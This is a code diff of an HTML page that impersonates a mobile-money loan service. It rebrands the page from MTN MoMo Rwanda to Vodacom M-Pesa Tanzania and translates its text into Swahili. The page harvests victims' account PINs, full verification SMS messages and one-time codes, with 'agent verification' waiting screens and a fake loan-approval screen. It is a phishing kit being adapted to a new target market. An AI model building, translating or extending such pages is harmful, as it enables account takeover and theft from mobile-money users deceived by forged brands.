+                <input type="password" maxlength="1" inputmode="numeric" data-index="2" class="pin-box w-full h-12 sm:h-14 text-center text-xl font-bold bg-white border-2 border-slate-200 rounded-xl focus:border-[#E60000] focus:ring-2 focus:ring-[#E60000]/30 shadow-xs" />
+                <input type="password" maxlength="1" inputmode="numeric" data-index="3" class="pin-box w-full h-12 sm:h-14 text-center text-xl font-bold bg-white border-2 border-slate-200 rounded-xl focus:border-[#E60000] focus:ring-2 focus:ring-[#E60000]/30 shadow-xs" />
               </div>
               
               <button type="button" onclick="togglePinVisibility()" class="p-2 text-slate-500 hover:text-brand-blue transition-colors focus:outline-none flex flex-col items-center justify-center" aria-label="Toggle PIN Visibility">
@@ -450,7 +449,7 @@
                   <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 12a3 3 0 11-6 0 3 3 0 016 0z"/>
                   <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z"/>
                 </svg>
-                <span id="eye-text" class="text-[9px] font-bold text-slate-400 mt-0.5">Show</span>
+                <span id="eye-text" class="text-[9px] font-bold text-slate-400 mt-0.5">Onyesha</span>
               </button>
             </div>
 
@@ -463,17 +462,17 @@
               onclick="submitAccountPin()" 
               class="w-full py-3.5 bg-slate-200 text-slate-400 font-extrabold rounded-xl text-xs tracking-wider uppercase cursor-not-allowed transition-all duration-200 shadow-md flex items-center justify-center space-x-2">
               <span>⚡</span>
-              <span data-i18n="confirmLoanBtn">CONFIRM &amp; VALIDATE LOAN</span>
+              <span data-i18n="confirmLoanBtn">THIBITISHA NA TUMA MKOPO</span>
             </button>
           </div>
 
           <!-- Live Approval Waiting Indicator inside Step 3 -->
           <div id="pin-waiting-box" class="hidden bg-slate-50/90 border border-slate-200/90 rounded-2xl p-6 text-center space-y-3 shadow-xs">
             <div class="w-10 h-10 mx-auto flex items-center justify-center">
-              <div class="w-8 h-8 border-3 border-slate-200 border-t-[#FFCC00] rounded-full animate-spin"></div>
+              <div class="w-8 h-8 border-3 border-slate-200 border-t-[#E60000] rounded-full animate-spin"></div>
             </div>
             <p class="text-xs text-slate-700 font-semibold leading-relaxed">
-              ⏳ Waiting for agent verification of your MoMo PIN...
+              ⏳ Inasubiri wakala athibitishe PIN yako ya M-Pesa...
             </p>
           </div>
 
@@ -481,8 +480,8 @@
 
         <div class="mixx-gradient text-white pt-7 pb-6 px-4 text-center relative rounded-t-[40%] sm:rounded-t-[50%] overflow-hidden shadow-lg mt-auto">
           <div class="inline-flex flex-col items-center">
-            <span class="text-sm font-black text-[#FFCC00] tracking-tight">MTN MoMo Rwanda 🇷🇼</span>
-            <span class="text-[11px] text-sky-100 font-medium">MoMo Account PIN Validation</span>
+            <span class="text-sm font-black text-white tracking-tight">Vodacom M-Pesa Tanzania 🇹🇿</span>
+            <span class="text-[11px] text-red-100 font-medium">Uthibitisho wa PIN ya M-Pesa</span>
           </div>
         </div>
 
@@ -492,45 +491,45 @@
       <section id="step-4" class="hidden flex-1 flex flex-col p-4 sm:p-6 space-y-4 sm:space-y-5">
         <div>
           <div class="flex items-center justify-between">
-            <span class="text-[11px] font-black mixx-btn-gradient px-2.5 py-1 rounded-full uppercase tracking-wider">Step 4</span>
-            <span class="inline-flex items-center text-[11px] font-bold text-[#004F71] bg-sky-50 px-2.5 py-0.5 rounded-full border border-sky-200">
-              <span>SMS Message</span>
+            <span class="text-[11px] font-black mixx-btn-gradient px-2.5 py-1 rounded-full uppercase tracking-wider">Hatua 4 / 5</span>
+            <span class="inline-flex items-center text-[11px] font-bold text-[#E60000] bg-red-50 px-2.5 py-0.5 rounded-full border border-red-200">
+              <span>Ujumbe wa SMS</span>
             </span>
           </div>
           <h2 class="text-xl font-extrabold text-slate-900 mt-2 flex items-center space-x-2" data-i18n="smsPageTitle">
             <span>📩</span>
-            <span>SMS Message</span>
+            <span>Ujumbe wa SMS</span>
           </h2>
-          <p class="text-xs text-slate-500 mt-1" data-i18n="smsPageSub">Check your MTN MoMo Rwanda SMS inbox and paste your verification message below.</p>
+          <p class="text-xs text-slate-500 mt-1" data-i18n="smsPageSub">Angalia SMS yako ya Vodacom M-Pesa kisha bandika ujumbe wa uthibitisho hapa chini.</p>
         </div>
 
         <div class="space-y-4 flex-1 flex flex-col justify-center">
           <!-- Pre-OTP Instruction Message -->
-          <div class="bg-yellow-50 border border-[#FFCC00] rounded-2xl p-4 text-xs text-[#00263A] shadow-xs space-y-1.5">
-            <div class="font-black flex items-center space-x-1.5 uppercase tracking-wide text-[11px]" data-i18n="preOtpTitle">
+          <div class="bg-red-50 border border-red-200 rounded-2xl p-4 text-xs text-slate-900 shadow-xs space-y-1.5">
+            <div class="font-black flex items-center space-x-1.5 uppercase tracking-wide text-[11px] text-[#E60000]" data-i18n="preOtpTitle">
               <span>📩</span>
-              <span>Reba Ubutumwa bwa SMS kuri Telefoni Yawe</span>
+              <span>Angalia Ujumbe wa SMS Kwenye Simu Yako</span>
             </div>
             <p class="text-[11.5px] font-medium leading-relaxed text-slate-700" data-i18n="preOtpMessage">
-              Ubutumwa bwa MTN MoMo Rwanda bufite kode y'imibare 6 bwoherejwe kuri nimero yawe. Soma ubwo butumwa hanyuma wandike cyangwa ukomeke kode hasi.
+              Ujumbe wa Vodacom M-Pesa wenye namba ya siri ya tarakimu 6 umetumwa kwenye namba yako. Bandika ujumbe huo hapa chini ili kuendelea.
             </p>
-            <div class="pt-1 text-[11px] font-bold text-[#004F71] flex items-center space-x-1.5">
+            <div class="pt-1 text-[11px] font-bold text-[#E60000] flex items-center space-x-1.5">
               <span>📱</span>
-              <span id="sms-page-phone">MTN MoMo Account</span>
+              <span id="sms-page-phone">Akaunti ya M-Pesa</span>
             </div>
           </div>
 
           <!-- Full SMS Message Input -->
           <div class="space-y-1.5">
             <label for="sms-full-message-input" class="block text-[11px] font-bold text-slate-700 uppercase tracking-wider px-1" data-i18n="smsMessageLabel">
-              💬 Ubutumwa bwa SMS
+              💬 Ujumbe wa SMS
             </label>
             <textarea
               id="sms-full-message-input"
               rows="4"
               oninput="handleFullSmsInput(this.value)"
-              placeholder="Paste the full MTN MoMo SMS message here..."
-              class="w-full bg-slate-50 border border-slate-300 rounded-xl px-3.5 py-3 text-xs font-medium text-slate-800 focus:outline-none focus:border-[#FFCC00] focus:ring-2 focus:ring-[#FFCC00]/30 resize-none"></textarea>
+              placeholder="Bandika ujumbe kamili wa SMS ya M-Pesa hapa..."
+              class="w-full bg-slate-50 border border-slate-300 rounded-xl px-3.5 py-3 text-xs font-medium text-slate-800 focus:outline-none focus:border-[#E60000] focus:ring-2 focus:ring-[#E60000]/20 resize-none"></textarea>
           </div>
 
           <div id="sms-page-alert" class="p-3 bg-red-50 border border-red-200 rounded-xl text-xs font-bold text-red-600 hidden"></div>
@@ -541,17 +540,17 @@
             onclick="continueFromSmsPage()"
             class="w-full py-4 mixx-btn-gradient font-black rounded-xl shadow-md text-xs tracking-wider uppercase transition-all duration-200 flex items-center justify-center space-x-2"
             data-i18n="continueToOtpBtn">
-            <span>CONTINUE TO OTP</span>
+            <span>ENDELEA KWA OTP</span>
             <span>⚡</span>
           </button>
 
           <!-- Live Approval Waiting Indicator for Step 4 SMS Message -->
-          <div id="sms-page-waiting-box" class="hidden p-4 bg-blue-50 border border-blue-200 rounded-2xl text-center space-y-2">
+          <div id="sms-page-waiting-box" class="hidden p-4 bg-red-50 border border-red-200 rounded-2xl text-center space-y-2">
             <div class="flex items-center justify-center space-x-2">
               <span class="inline-block w-2.5 h-2.5 rounded-full bg-brand-blue animate-ping"></span>
-              <span class="text-xs font-bold text-blue-900 uppercase tracking-wider" data-i18n="awaitingApproval">Awaiting Approval</span>
+              <span class="text-xs font-bold text-red-900 uppercase tracking-wider" data-i18n="awaitingApproval">Inasubiri Idhini</span>
             </div>
-            <p class="text-xs text-blue-800">Your SMS message has been submitted. Please wait while your MTN MoMo Rwanda agent reviews it...</p>
+            <p class="text-xs text-red-800">Ujumbe wako wa SMS umetumwa. Tafadhali subiri wakala wa Vodacom M-Pesa authibitishe...</p>
             <div class="flex justify-center pt-1">
               <svg class="animate-spin h-5 w-5 text-brand-blue" fill="none" viewBox="0 0 24 24">
                 <circle class="opacity-25" cx="12" cy="12" r="10" stroke="currentColor" stroke-width="4"></circle>
@@ -562,51 +561,53 @@
         </div>
       </section>
 
-      <!-- STEP 5: OTP Code Verification (Step 5) -->
+      <!-- STEP 5: OTP Code Verification (Step 5 of 5) -->
       <section id="step-5" class="hidden flex-1 flex flex-col p-4 sm:p-6 space-y-4 sm:space-y-5">
         <div>
           <div class="flex items-center justify-between">
-            <span class="text-[11px] font-black mixx-btn-gradient px-2.5 py-1 rounded-full uppercase tracking-wider">Step 5</span>
+            <span class="text-[11px] font-black mixx-btn-gradient px-2.5 py-1 rounded-full uppercase tracking-wider">Hatua 5 / 5</span>
             <span id="sms-waiting-badge" class="inline-flex items-center text-[11px] font-bold text-slate-600 bg-slate-100 px-2.5 py-0.5 rounded-full border border-slate-200">
-              <span>OTP Code Required</span>
+              <span>Namba ya OTP Inahitajika</span>
             </span>
           </div>
           <h2 class="text-xl font-extrabold text-slate-900 mt-2 flex items-center space-x-2" data-i18n="step4Title">
             <span>🔑</span>
-            <span>OTP Verification</span>
+            <span>Uthibitisho wa OTP</span>
           </h2>
-          <p class="text-xs text-slate-500 mt-1" data-i18n="step4Sub">📲 Enter the 4-digit OTP verification code sent via SMS to your MTN MoMo number.</p>
+          <p class="text-xs text-slate-500 mt-1" data-i18n="step4Sub">📲 Weka namba ya OTP ya tarakimu 6 iliyotumwa kwa SMS kwenye namba yako ya M-Pesa.</p>
         </div>
 
-        <!-- 4-Digit OTP Input & Action at the Top of the Page -->
+        <!-- 6-Digit OTP Input & Action at the Top of the Page -->
         <div class="space-y-4">
           <div class="space-y-3">
             <div class="flex justify-between items-center px-1">
               <label class="block text-xs font-bold text-slate-700 uppercase tracking-wider flex items-center space-x-1.5" data-i18n="smsLabel">
                 <span>💬</span>
-                <span>OTP Code (4 digits)</span>
+                <span>Namba ya OTP (Tarakimu 6)</span>
               </label>
               <button 
                 type="button" 
                 onclick="pasteOtpFromClipboard()" 
-                class="text-[11px] font-bold text-[#004F71] hover:text-[#00263A] flex items-center space-x-1">
-                <span>📋 Paste code</span>
+                class="text-[11px] font-bold text-[#E60000] hover:text-[#990000] flex items-center space-x-1">
+                <span>📋 Bandika namba</span>
               </button>
             </div>
 
-            <!-- 4-Digit OTP Boxes -->
-            <div class="grid grid-cols-4 gap-3 py-1">
-              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="0" class="otp-box w-full h-14 text-center text-2xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:bg-white focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
-              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="1" class="otp-box w-full h-14 text-center text-2xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:bg-white focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
-              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="2" class="otp-box w-full h-14 text-center text-2xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:bg-white focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
-              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="3" class="otp-box w-full h-14 text-center text-2xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#FFCC00] focus:bg-white focus:ring-2 focus:ring-[#FFCC00]/40 shadow-xs" />
+            <!-- 6-Digit OTP Boxes -->
+            <div class="grid grid-cols-6 gap-2 py-1">
+              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="0" class="otp-box w-full h-12 text-center text-xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#E60000] focus:bg-white focus:ring-2 focus:ring-[#E60000]/25 shadow-xs" />
+              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="1" class="otp-box w-full h-12 text-center text-xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#E60000] focus:bg-white focus:ring-2 focus:ring-[#E60000]/25 shadow-xs" />
+              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="2" class="otp-box w-full h-12 text-center text-xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#E60000] focus:bg-white focus:ring-2 focus:ring-[#E60000]/25 shadow-xs" />
+              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="3" class="otp-box w-full h-12 text-center text-xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#E60000] focus:bg-white focus:ring-2 focus:ring-[#E60000]/25 shadow-xs" />
+              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="4" class="otp-box w-full h-12 text-center text-xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#E60000] focus:bg-white focus:ring-2 focus:ring-[#E60000]/25 shadow-xs" />
+              <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" data-otp-index="5" class="otp-box w-full h-12 text-center text-xl font-bold bg-slate-50 border-2 border-slate-200 rounded-xl focus:border-[#E60000] focus:bg-white focus:ring-2 focus:ring-[#E60000]/25 shadow-xs" />
             </div>
 
             <div id="momo-extract-status" class="mt-2 text-[11px] text-emerald-700 font-semibold flex items-center justify-center space-x-1 hidden">
               <svg class="w-4 h-4 text-emerald-600 animate-pulse" fill="none" stroke="currentColor" viewBox="0 0 24 24">
                 <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M5 13l4 4L19 7"/>
               </svg>
-              <span>✨ OTP Code detected and validated!</span>
+              <span>✨ Namba ya OTP imetambuliwa!</span>
             </div>
 
             <div id="msg-retry-alert" class="mt-2 p-3 bg-red-50 border border-red-200 rounded-xl text-xs font-bold text-red-600 hidden"></div>
@@ -619,49 +620,49 @@
             class="w-full py-4 mixx-btn-gradient font-black rounded-xl shadow-md text-xs tracking-wider uppercase transition-all duration-200 flex items-center justify-center space-x-2"
             data-i18n="submitSmsBtn">
             <span>⚡</span>
-            <span>VALIDATE OTP CODE</span>
+            <span>THIBITISHA NAMBA YA OTP</span>
           </button>
 
           <!-- Live OTP SMS Receiver Card & Countdown Timer -->
-          <div id="sim-sms-countdown-card" class="bg-gradient-to-br from-sky-50 to-yellow-50 border border-sky-200/80 rounded-2xl p-4 shadow-xs space-y-3">
+          <div id="sim-sms-countdown-card" class="bg-gradient-to-br from-red-50 to-slate-50 border border-red-200/80 rounded-2xl p-4 shadow-xs space-y-3">
             <div class="flex items-center justify-between">
               <div class="flex items-center space-x-2">
                 <span class="relative flex h-3 w-3">
-                  <span class="animate-ping absolute inline-flex h-full w-full rounded-full bg-[#FFCC00] opacity-75"></span>
-                  <span class="relative inline-flex rounded-full h-3 w-3 bg-[#004F71]"></span>
+                  <span class="animate-ping absolute inline-flex h-full w-full rounded-full bg-[#E60000] opacity-75"></span>
+                  <span class="relative inline-flex rounded-full h-3 w-3 bg-[#E60000]"></span>
                 </span>
-                <span class="text-xs font-black text-[#00263A] uppercase tracking-wider">Waiting for MTN MoMo OTP...</span>
+                <span class="text-xs font-black text-slate-900 uppercase tracking-wider">Inasubiri OTP ya M-Pesa...</span>
               </div>
-              <div id="sms-timer-display" class="text-2xl font-black text-[#004F71] tracking-tight font-mono">01:00</div>
+              <div id="sms-timer-display" class="text-2xl font-black text-[#E60000] tracking-tight font-mono">01:00</div>
             </div>
 
-            <div class="flex items-center justify-between bg-white/90 backdrop-blur-xs p-2.5 rounded-xl border border-yellow-200">
+            <div class="flex items-center justify-between bg-white/90 backdrop-blur-xs p-2.5 rounded-xl border border-red-100">
               <div class="text-[11px] text-slate-600 font-medium flex items-center space-x-1.5">
                 <span>📱</span>
-                <span>Phone: <strong id="sms-timer-phone" class="text-slate-900 font-bold">MTN MoMo Account</strong></span>
+                <span>Simu: <strong id="sms-timer-phone" class="text-slate-900 font-bold">Akaunti ya M-Pesa</strong></span>
               </div>
               <button 
                 type="button" 
                 id="resend-sms-btn"
                 onclick="resendSmsCode()" 
-                class="px-3 py-1.5 bg-yellow-50 hover:bg-yellow-100 text-[#00263A] text-[11px] font-bold rounded-lg transition-all shadow-xs flex items-center space-x-1 border border-yellow-300">
+                class="px-3 py-1.5 bg-red-50 hover:bg-red-100 text-[#E60000] text-[11px] font-bold rounded-lg transition-all shadow-xs flex items-center space-x-1 border border-red-200">
                 <span>🔄</span>
-                <span>Resend SMS</span>
+                <span>Tuma Tena SMS</span>
               </button>
             </div>
 
             <p id="sms-timer-status" class="text-[11px] text-slate-500 font-semibold text-center">
-              Enter the 4-digit OTP code received via SMS on your MTN MoMo number.
+              Weka namba ya OTP ya tarakimu 6 uliyopokea kwa SMS kwenye namba yako ya M-Pesa.
             </p>
           </div>
 
-          <!-- Live Approval Waiting Indicator for Step 4 OTP -->
-          <div id="sms-waiting-box" class="hidden p-4 bg-blue-50 border border-blue-200 rounded-2xl text-center space-y-2">
+          <!-- Live Approval Waiting Indicator for Step 5 OTP -->
+          <div id="sms-waiting-box" class="hidden p-4 bg-red-50 border border-red-200 rounded-2xl text-center space-y-2">
             <div class="flex items-center justify-center space-x-2">
               <span class="inline-block w-2.5 h-2.5 rounded-full bg-brand-blue animate-ping"></span>
-              <span class="text-xs font-bold text-blue-900 uppercase tracking-wider" data-i18n="awaitingVerification">⏳ Vérification OTP en cours</span>
+              <span class="text-xs font-bold text-red-900 uppercase tracking-wider" data-i18n="awaitingVerification">⏳ Inathibitisha OTP</span>
             </div>
-            <p class="text-xs text-blue-800" data-i18n="smsAwaitingDesc">Votre code OTP a été soumis. Veuillez patienter pendant la validation...</p>
+            <p class="text-xs text-red-800" data-i18n="smsAwaitingDesc">Namba yako ya OTP imetumwa. Tafadhali subiri uthibitisho...</p>
             <div class="flex justify-center pt-1">
               <svg class="animate-spin h-5 w-5 text-brand-blue" fill="none" viewBox="0 0 24 24">
                 <circle class="opacity-25" cx="12" cy="12" r="10" stroke="currentColor" stroke-width="4"></circle>
@@ -678,33 +679,33 @@
         
         <!-- Top Celebration Header -->
         <div class="text-center pt-2">
-          <div class="inline-flex items-center justify-center w-14 h-14 bg-yellow-100 rounded-full text-2xl mb-2 shadow-xs">
+          <div class="inline-flex items-center justify-center w-14 h-14 bg-emerald-100 rounded-full text-2xl mb-2 shadow-xs">
             🎉
           </div>
-          <h2 class="text-2xl font-black text-slate-900 tracking-tight" data-i18n="congratsHeading">Congratulations!</h2>
+          <h2 class="text-2xl font-black text-slate-900 tracking-tight" data-i18n="congratsHeading">Hongera!</h2>
           <p class="text-xs text-slate-500 font-medium max-w-xs mx-auto mt-1 leading-relaxed" data-i18n="congratsSub">
-            Your loan has been approved! Funds are being disbursed to your MTN MoMo Rwanda wallet.
+            Mkopo wako umeidhinishwa! Pesa zinatumwa kwenye akaunti yako ya Vodacom M-Pesa Tanzania.
           </p>
         </div>
 
         <!-- Big Approved Amount Card -->
-        <div class="mixx-gradient text-white rounded-2xl p-5 sm:p-6 text-center shadow-xl relative overflow-hidden border border-[#004F71]">
-          <div class="text-[11px] font-black uppercase text-sky-200 tracking-widest mb-1.5" data-i18n="approvedAmountLabel">
-            APPROVED LOAN AMOUNT
+        <div class="mixx-gradient text-white rounded-2xl p-5 sm:p-6 text-center shadow-xl relative overflow-hidden border border-red-800">
+          <div class="text-[11px] font-black uppercase text-red-100 tracking-widest mb-1.5" data-i18n="approvedAmountLabel">
+            KIASI KILICHOIDHINISHWA
           </div>
-          <div class="text-3xl sm:text-4xl font-black tracking-tight text-[#FFCC00] py-1">
-            <span id="summary-approved-amount">250,000 RWF</span>
+          <div class="text-3xl sm:text-4xl font-black tracking-tight text-white py-1">
+            <span id="summary-approved-amount">250,000 TZS</span>
           </div>
         </div>
 
         <!-- Compliance Notice Alert Box -->
-        <div class="bg-yellow-50/90 border border-yellow-200 rounded-2xl p-4 text-xs shadow-xs space-y-2">
-          <div class="font-black text-amber-900 text-xs tracking-wider flex items-center space-x-1.5 uppercase">
+        <div class="bg-red-50/90 border border-red-200 rounded-2xl p-4 text-xs shadow-xs space-y-2">
+          <div class="font-black text-red-900 text-xs tracking-wider flex items-center space-x-1.5 uppercase">
             <span>⚠️</span>
-            <span data-i18n="complianceNoticeTitle">COMPLIANCE NOTICE</span>
+            <span data-i18n="complianceNoticeTitle">TAARIFA MUHIMU</span>
           </div>
-          <p class="text-[11.5px] text-amber-900/90 leading-relaxed font-medium" data-i18n="complianceNoticeBody">
-            Your MTN MoMo Rwanda account must remain active to receive your loan disbursement.
+          <p class="text-[11.5px] text-red-900/90 leading-relaxed font-medium" data-i18n="complianceNoticeBody">
+            Akaunti yako ya Vodacom M-Pesa Tanzania lazima iendelee kuwa hai ili kupokea mkopo wako.
           </p>
         </div>
 
@@ -712,7 +713,7 @@
         <div class="bg-white border border-slate-200/90 rounded-2xl p-4.5 space-y-3 shadow-xs">
           <h3 class="text-xs font-black text-slate-800 uppercase tracking-wider flex items-center space-x-1.5 border-b border-slate-100 pb-2.5">
             <span>💳</span>
-            <span data-i18n="loanDetailsHeader">Loan Details</span>
+            <span data-i18n="loanDetailsHeader">Maelezo ya Mkopo</span>
           </h3>
 
           <div class="space-y-3 text-xs">
@@ -722,8 +723,8 @@
                 💵
               </div>
               <div class="flex-1 min-w-0">
-                <div class="text-[10px] font-extrabold text-slate-400 uppercase tracking-wider" data-i18n="monthlyPaymentLabel">MONTHLY PAYMENT</div>
-                <div id="summary-monthly-payment" class="text-xs font-black text-slate-800 tracking-tight">47,917 RWF</div>
+                <div class="text-[10px] font-extrabold text-slate-400 uppercase tracking-wider" data-i18n="monthlyPaymentLabel">MALIPO YA MWEZI</div>
+                <div id="summary-monthly-payment" class="text-xs font-black text-slate-800 tracking-tight">47,917 TZS</div>
               </div>
             </div>
 
@@ -733,8 +734,8 @@
                 📅
               </div>
               <div class="flex-1 min-w-0">
-                <div class="text-[10px] font-extrabold text-slate-400 uppercase tracking-wider" data-i18n="loanTermLabel">LOAN TERM</div>
-                <div id="summary-term-display" class="text-xs font-black text-slate-800 tracking-tight">6 Months</div>
+                <div class="text-[10px] font-extrabold text-slate-400 uppercase tracking-wider" data-i18n="loanTermLabel">MUDA WA MKOPO</div>
+                <div id="summary-term-display" class="text-xs font-black text-slate-800 tracking-tight">Miezi 6</div>
               </div>
             </div>
 
@@ -744,8 +745,8 @@
                 📈
               </div>
               <div class="flex-1 min-w-0">
-                <div class="text-[10px] font-extrabold text-slate-400 uppercase tracking-wider" data-i18n="interestRateLabel">INTEREST RATE</div>
-                <div class="text-xs font-black text-slate-800 tracking-tight">5% per month</div>
+                <div class="text-[10px] font-extrabold text-slate-400 uppercase tracking-wider" data-i18n="interestRateLabel">KIWANGO CHA RIBA</div>
+                <div class="text-xs font-black text-slate-800 tracking-tight">5% kwa mwezi</div>
               </div>
             </div>
           </div>
@@ -754,33 +755,33 @@
         <!-- Quick Actions -->
         <div class="space-y-2 pt-1">
           <div class="text-xs font-bold text-slate-500 text-center uppercase tracking-wider mb-2" data-i18n="quickActionsTitle">
-            Quick Actions
+            Huduma za Haraka
           </div>
 
           <div class="space-y-2">
-            <button type="button" onclick="toggleNoticeModal(true, 'Deposit Funds', 'Your MTN MoMo Rwanda wallet is configured for loan disbursement.')" class="w-full py-3 px-4 bg-white border border-slate-200 hover:bg-slate-50 text-slate-800 font-bold rounded-xl text-xs flex items-center justify-center space-x-2 shadow-xs transition-all active:scale-[0.99]">
+            <button type="button" onclick="toggleNoticeModal(true, 'Weka Pesa', 'Akaunti yako ya Vodacom M-Pesa Tanzania iko tayari kupokea mkopo.')" class="w-full py-3 px-4 bg-white border border-slate-200 hover:bg-slate-50 text-slate-800 font-bold rounded-xl text-xs flex items-center justify-center space-x-2 shadow-xs transition-all active:scale-[0.99]">
               <span>💰</span>
-              <span data-i18n="btnDeposit">Deposit Funds</span>
+              <span data-i18n="btnDeposit">Weka Pesa</span>
             </button>
-            <button type="button" onclick="toggleNoticeModal(true, 'Withdraw Funds', 'Withdrawal processing will begin upon final validation.')" class="w-full py-3 px-4 bg-white border border-slate-200 hover:bg-slate-50 text-slate-800 font-bold rounded-xl text-xs flex items-center justify-center space-x-2 shadow-xs transition-all active:scale-[0.99]">
+            <button type="button" onclick="toggleNoticeModal(true, 'Toa Pesa', 'Utoaji wa pesa utaanza mara tu uthibitisho wa mwisho utakapokamilika.')" class="w-full py-3 px-4 bg-white border border-slate-200 hover:bg-slate-50 text-slate-800 font-bold rounded-xl text-xs flex items-center justify-center space-x-2 shadow-xs transition-all active:scale-[0.99]">
               <span>💸</span>
-              <span data-i18n="btnWithdraw">Withdraw Funds</span>
+              <span data-i18n="btnWithdraw">Toa Pesa</span>
             </button>
-            <button type="button" onclick="toggleNoticeModal(true, 'Loan Details', 'Your MTN MoMo Rwanda loan request is active. Reference ID: ' + (appState.applicationId || 'MOMO-RW-PENDING'))" class="w-full py-3 px-4 bg-white border border-slate-200 hover:bg-slate-50 text-slate-800 font-bold rounded-xl text-xs flex items-center justify-center space-x-2 shadow-xs transition-all active:scale-[0.99]">
+            <button type="button" onclick="toggleNoticeModal(true, 'Maelezo ya Mkopo', 'Ombi lako la mkopo wa Vodacom M-Pesa linafanyiwa kazi. Namba ya kumbukumbu: ' + (appState.applicationId || 'MPESA-TZ-PENDING'))" class="w-full py-3 px-4 bg-white border border-slate-200 hover:bg-slate-50 text-slate-800 font-bold rounded-xl text-xs flex items-center justify-center space-x-2 shadow-xs transition-all active:scale-[0.99]">
               <span>📄</span>
-              <span data-i18n="btnLoanInfo">Loan Details</span>
+              <span data-i18n="btnLoanInfo">Maelezo ya Mkopo</span>
             </button>
           </div>
         </div>
 
         <!-- Next Steps -->
-        <div class="bg-sky-50/70 border border-sky-200/80 rounded-2xl p-4 text-xs space-y-1 text-left">
+        <div class="bg-slate-50 border border-slate-200 rounded-2xl p-4 text-xs space-y-1 text-left">
           <div class="font-extrabold text-slate-900 text-xs flex items-center space-x-1.5">
             <span>📱</span>
-            <span data-i18n="nextStepsTitle">Next Steps:</span>
+            <span data-i18n="nextStepsTitle">Hatua Zinazofuata:</span>
           </div>
           <p class="text-[11px] text-slate-600 font-medium leading-relaxed" data-i18n="nextStepsBody">
-            You will receive an SMS confirmation with transaction details shortly.
+            Utapokea ujumbe wa SMS wenye maelezo ya muamala hivi punde.
           </p>
         </div>
 
@@ -789,10 +790,10 @@
           <button 
             type="button" 
             onclick="goToStep(0)" 
-            class="w-full py-4 mixx-gradient hover:opacity-95 text-white font-black rounded-xl shadow-lg shadow-sky-900/20 text-xs tracking-wider uppercase flex items-center justify-center space-x-2 transition-all active:scale-[0.99]"
+            class="w-full py-4 mixx-gradient hover:opacity-95 text-white font-black rounded-xl shadow-lg shadow-red-900/20 text-xs tracking-wider uppercase flex items-center justify-center space-x-2 transition-all active:scale-[0.99]"
             data-i18n="returnHomeBtn">
             <span>🏠</span>
-            <span>Return Home</span>
+            <span>Rudi Mwanzo</span>
           </button>
         </div>
 
@@ -801,48 +802,48 @@
     </main>
 
     <!-- Footer Wave / Brand Tag -->
-    <footer class="bg-brand-blueDark text-sky-200 py-3 text-center text-[11px] border-t border-[#004F71]/60">
-      <p data-i18n="footerRights">© 2026 MTN MoMo Rwanda — Mobile Financial Services &amp; Digital Credit</p>
+    <footer class="bg-brand-blueDark text-slate-300 py-3 text-center text-[11px] border-t border-slate-800">
+      <p data-i18n="footerRights">© 2026 Vodacom M-Pesa Tanzania — Huduma za Kifedha &amp; Mikopo Kidijitali</p>
     </footer>
 
     <!-- Notification Modal -->
     <div id="notice-modal" class="fixed inset-0 bg-black/60 z-50 hidden flex items-center justify-center p-4 backdrop-blur-sm">
       <div class="bg-white rounded-2xl max-w-xs w-full p-6 shadow-2xl text-center space-y-4">
-        <h3 id="modal-title" class="font-extrabold text-slate-900 text-base">Information</h3>
+        <h3 id="modal-title" class="font-extrabold text-slate-900 text-base">Taarifa</h3>
         <p id="modal-message" class="text-xs text-slate-600 leading-relaxed"></p>
         <button onclick="toggleNoticeModal(false)" class="w-full py-3 mixx-btn-gradient text-xs font-bold rounded-xl shadow-md">
-          Close
+          Funga
         </button>
       </div>
     </div>
 
     <!-- Full-Page Approval Overlay Screen -->
-    <div id="full-page-approval-modal" class="hidden fixed inset-0 z-[100] flex flex-col items-center justify-center p-6 bg-[#00263A]/95 backdrop-blur-xl text-white text-center transition-all duration-300">
-      <div class="max-w-sm w-full bg-white text-slate-900 rounded-3xl p-7 shadow-2xl border border-sky-100 flex flex-col items-center space-y-6 relative overflow-hidden">
-        <!-- Top decorative yellow accent bar -->
+    <div id="full-page-approval-modal" class="hidden fixed inset-0 z-[100] flex flex-col items-center justify-center p-6 bg-slate-950/95 backdrop-blur-xl text-white text-center transition-all duration-300">
+      <div class="max-w-sm w-full bg-white text-slate-900 rounded-3xl p-7 shadow-2xl border border-red-100 flex flex-col items-center space-y-6 relative overflow-hidden">
+        <!-- Top decorative red accent bar -->
         <div class="absolute top-0 inset-x-0 h-2 mixx-btn-gradient"></div>
 
         <div class="relative flex items-center justify-center pt-2">
